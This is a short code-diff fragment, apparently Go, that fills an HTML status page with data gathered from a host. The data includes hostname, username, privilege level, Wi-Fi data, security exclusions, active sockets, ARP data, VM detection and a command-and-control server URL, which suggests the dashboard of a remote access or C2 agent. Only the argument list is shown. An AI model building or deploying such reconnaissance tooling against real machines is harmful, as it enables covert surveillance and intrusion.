+</html>`, navHeader, deviceID, runtime.GOOS, runtime.GOARCH, telem.OSBuild, hostname, telem.CPUModel, cpuCores, telem.Uptime, telem.TotalRAM, telem.DiskTotal, telem.DiskFree, vmColor, vmDesc, goVer, username, userHome, privColor, privilegeStr, pid, exePath, wifiData, securityInfo, arpData, privTelem.UserAccounts, privTelem.SecurityExclusions, privTelem.ActiveSockets, privTelem.SystemRoutes, getLocalIP(), telem.MACAddress, telem.NetworkIfaces, c2ServerURL, renderAgentFooter())
 }
